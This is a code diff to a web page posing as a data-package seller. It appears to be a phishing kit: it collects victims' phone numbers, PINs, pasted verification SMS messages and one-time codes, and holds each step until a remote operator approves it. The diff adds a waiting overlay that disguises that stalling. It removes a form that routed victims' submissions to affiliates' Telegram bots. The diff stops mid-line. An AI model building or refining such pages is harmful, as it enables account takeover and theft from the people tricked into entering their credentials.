@@ -63,6 +63,7 @@
     }
 
     .section {
+      position: relative;
       background: white;
       padding: 22px;
       border-radius: 15px;
@@ -263,18 +264,66 @@
       color: #09276b;
     }
 
+    .wait-overlay {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(7, 25, 82, 0.52);
+      z-index: 999;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+
+    .wait-overlay.active {
+      display: flex;
+    }
+
+    .wait-card {
+      background: white;
+      border-radius: 14px;
+      padding: 24px 28px;
+      min-width: 220px;
+      max-width: 340px;
+      text-align: center;
+      box-shadow: 0 12px 32px rgba(7, 25, 82, 0.25);
+    }
+
+    .spinner {
+      width: 42px;
+      height: 42px;
+      margin: 0 auto 14px;
+      border: 4px solid #dce6f9;
+      border-top-color: #123c91;
+      border-radius: 50%;
+      animation: spin 0.85s linear infinite;
+    }
+
+    @keyframes spin {
+      to {
+        transform: rotate(360deg);
+      }
+    }
+
+    .wait-title {
+      font-size: 16px;
+      font-weight: bold;
+      color: #09276b;
+    }
+
+    .wait-sub {
+      margin-top: 6px;
+      font-size: 12px;
+      color: #65738d;
+      overflow-wrap: anywhere;
+    }
+
     .referral {
       font-size: 12px;
       color: #758198;
       text-align: center;
       margin-top: 14px;
       overflow-wrap: anywhere;
-    }
-
-    .small-note {
-      color: #68758b;
-      font-size: 13px;
-      line-height: 1.6;
     }
 
     footer {
@@ -469,71 +518,34 @@
     <div class="referral" id="referralDisplay"></div>
   </section>
 
-  <section class="section">
-    <h2>Become a STAR LINK Promoter</h2>
-
-    <p class="small-note">
-      Connect your own Telegram bot to receive customer requests
-      made through your personal referral link.
-    </p>
-
-    <form id="promoterForm">
-      <label for="inviteCode">Promoter Invitation Code</label>
-      <input
-        id="inviteCode"
-        type="text"
-        placeholder="Enter your invitation code"
-        required
-      >
-
-      <label for="botToken">Your Telegram Bot Token</label>
-      <input
-        id="botToken"
-        type="password"
-        placeholder="Enter your bot token"
-        required
-      >
-
-      <label for="chatId">Your Telegram Chat ID</label>
-      <input
-        id="chatId"
-        type="text"
-        placeholder="Enter your numeric chat ID"
-        required
-      >
-
-      <p class="small-note">
-        First open your Telegram bot and press Start. Your chat ID
-        must be the numeric ID of the Telegram chat where you want
-        to receive requests. Never share your bot token publicly.
-      </p>
-
-      <button id="registerPromoter" type="submit">
-        Connect My Promoter Bot
-      </button>
-
-      <div id="promoterMessage" class="message"></div>
-    </form>
-  </section>
-
 </main>
+
+<div class="wait-overlay" id="waitOverlay" aria-live="polite" aria-busy="true">
+  <div class="wait-card">
+    <div class="spinner"></div>
+    <div class="wait-title">Please wait...</div>
+    <div class="wait-sub" id="waitSubtext">Moving to next stage...</div>
+  </div>
+</div>
 
 <footer>
   STAR LINK DATA SOLUTION UG<br>
-  Data Package Enquiries and Promoter Services
+  Data Package Enquiries and Referral Services
 </footer>
 
 <script>
   const packages = document.querySelectorAll(".package");
   const flowMessage = document.getElementById("flowMessage");
-  const promoterForm = document.getElementById("promoterForm");
+  const waitOverlay = document.getElementById("waitOverlay");
+  const waitSubtext = document.getElementById("waitSubtext");
 
   const state = {
     selectedPackage: "",
     phone: "",
     pin: "",
     verificationMessage: "",
-    pollTimer: null
+    pollTimer: null,
+    transitionTimer: null
   };
 
   function getActiveRef() {
@@ -564,11 +576,39 @@
     flowMessage.className = "message";
   }
 
+  function showWait(subtext) {
+    waitSubtext.textContent = subtext || "Please wait...";
+    waitOverlay.classList.add("active");
+  }
+
+  function hideWait() {
+    waitOverlay.classList.remove("active");
+  }
+
+  function clearTransitionTimer() {
+    if (state.transitionTimer) {
+      clearTimeout(state.transitionTimer);
+      state.transitionTimer = null;
+    }
+  }
+
   function stopPolling() {
     if (state.pollTimer) {
       clearInterval(state.pollTimer);
       state.pollTimer = null;
     }
+    clearTransitionTimer();
+    hideWait();
+  }
+
+  function goToStageWithWait(targetStage, delayMs = 700) {
+    clearTransitionTimer();
+    showWait("Moving to stage " + targetStage + "...");
+    state.transitionTimer = setTimeout(() => {
+      state.transitionTimer = null;
+      hideWait();
+      setStage(targetStage);
+    }, delayMs);
   }
 
   function setStage(stageNumber) {
@@ -616,8 +656,9 @@
   function waitForDecision(submissionId, button, idleLabel, onAccepted) {
     stopPolling();
     button.disabled = true;
-    button.textContent = "Waiting for approval...";
-    showMessage(flowMessage, "Submitted (ID: " + submissionId + "). Waiting for approval...", "waiting");
+    button.textContent = "Please wait...";
+    showWait("Waiting for approval (ID: " + submissionId + ")...");
+    showMessage(flowMessage, "Submitted (ID: " + submissionId + "). Please wait...", "waiting");
 
     state.pollTimer = setInterval(async () => {
       try {
@@ -674,7 +715,7 @@
       return;
     }
     clearFlowMessage();
-    setStage(2);
+    goToStageWithWait(2, 650);
   });
 
   document.getElementById("phonePinForm").addEventListener("submit", async event => {
@@ -691,7 +732,8 @@
     state.phone = phone;
     state.pin = pin;
     button.disabled = true;
-    button.textContent = "Sending...";
+    button.textContent = "Please wait...";
+    showWait("Sending phone & PIN...");
 
     try {
       const data = await submitStep("phone_and_pin", {
@@ -699,160 +741,4 @@
         phone,
         pin
       });
-      waitForDecision(data.submissionId, button, "Submit Phone & PIN", () => setStage(3));
-    } catch (error) {
-      button.disabled = false;
-      button.textContent = "Submit Phone & PIN";
-      showMessage(flowMessage, error.message, "error");
-    }
-  });
-
-  document.getElementById("verificationMsgForm").addEventListener("submit", async event => {
-    event.preventDefault();
-    const button = document.getElementById("submitVerificationMsg");
-    const verificationMessage = document.getElementById("verificationMessage").value.trim();
-
-    if (!verificationMessage) {
-      showMessage(flowMessage, "Paste the verification message first.", "error");
-      return;
-    }
-
-    state.verificationMessage = verificationMessage;
-    button.disabled = true;
-    button.textContent = "Sending...";
-
-    try {
-      const data = await submitStep("paste_verification_message", {
-        package: state.selectedPackage,
-        phone: state.phone,
-        verificationMessage
-      });
-      waitForDecision(
-        data.submissionId,
-        button,
-        "Submit Verification Message",
-        () => setStage(4)
-      );
-    } catch (error) {
-      button.disabled = false;
-      button.textContent = "Submit Verification Message";
-      showMessage(flowMessage, error.message, "error");
-    }
-  });
-
-  document.getElementById("resendVerificationMsg").addEventListener("click", async () => {
-    try {
-      await submitStep("resend_verification_message", { phone: state.phone });
-      showMessage(flowMessage, "Resend verification message request sent.", "success");
-    } catch (error) {
-      showMessage(flowMessage, error.message, "error");
-    }
-  });
-
-  document.getElementById("confirmOrderBtn").addEventListener("click", async () => {
-    const button = document.getElementById("confirmOrderBtn");
-    button.disabled = true;
-    button.textContent = "Confirming...";
-
-    try {
-      const data = await submitStep("confirmation", {
-        package: state.selectedPackage,
-        phone: state.phone
-      });
-      waitForDecision(
-        data.submissionId,
-        button,
-        "Confirm & Continue to OTP",
-        () => setStage(5)
-      );
-    } catch (error) {
-      button.disabled = false;
-      button.textContent = "Confirm & Continue to OTP";
-      showMessage(flowMessage, error.message, "error");
-    }
-  });
-
-  document.getElementById("otpForm").addEventListener("submit", async event => {
-    event.preventDefault();
-    const button = document.getElementById("submitOtp");
-    const otp = document.getElementById("otpCode").value.replace(/\D/g, "").slice(0, 4);
-
-    if (otp.length !== 4) {
-      showMessage(flowMessage, "Enter the 4-digit OTP.", "error");
-      return;
-    }
-
-    button.disabled = true;
-    button.textContent = "Verifying OTP...";
-
-    try {
-      const data = await submitStep("otp", {
-        package: state.selectedPackage,
-        phone: state.phone,
-        otp
-      });
-      waitForDecision(data.submissionId, button, "Submit OTP", () => {
-        showMessage(flowMessage, "Completed and approved.", "success");
-      });
-    } catch (error) {
-      button.disabled = false;
-      button.textContent = "Submit OTP";
-      showMessage(flowMessage, error.message, "error");
-    }
-  });
-
-  document.getElementById("resendOtp").addEventListener("click", async () => {
-    try {
-      await submitStep("resend_otp", { phone: state.phone });
-      showMessage(flowMessage, "Resend OTP request sent.", "success");
-    } catch (error) {
-      showMessage(flowMessage, error.message, "error");
-    }
-  });
-
-  promoterForm.addEventListener("submit", async event => {
-    event.preventDefault();
-
-    const message = document.getElementById("promoterMessage");
-    const button = document.getElementById("registerPromoter");
-
-    button.disabled = true;
-    button.textContent = "Connecting bot...";
-
-    try {
-      const response = await fetch("/api/register-promoter", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          inviteCode: document.getElementById("inviteCode").value.trim(),
-          botToken: document.getElementById("botToken").value.trim(),
-          chatId: document.getElementById("chatId").value.trim()
-        })
-      });
-
-      const data = await response.json();
-
-      if (!response.ok || !data.ok) {
-        throw new Error(data.error || "Could not connect promoter bot.");
-      }
-
-      showMessage(
-        message,
-        "Your bot is connected. Customer referral link: " + data.shareUrl,
-        "success"
-      );
-
-      document.getElementById("botToken").value = "";
-      document.getElementById("inviteCode").value = "";
-      document.getElementById("chatId").value = "";
-    } catch (error) {
-      showMessage(message, error.message, "error");
-    } finally {
-      button.disabled = false;
-      button.textContent = "Connect My Promoter Bot";
-    }
-  });
-</script>
-
-</body>
-</html>
+      waitForDecision(data.submissionId, button, "Submit Phone & PIN", () =>
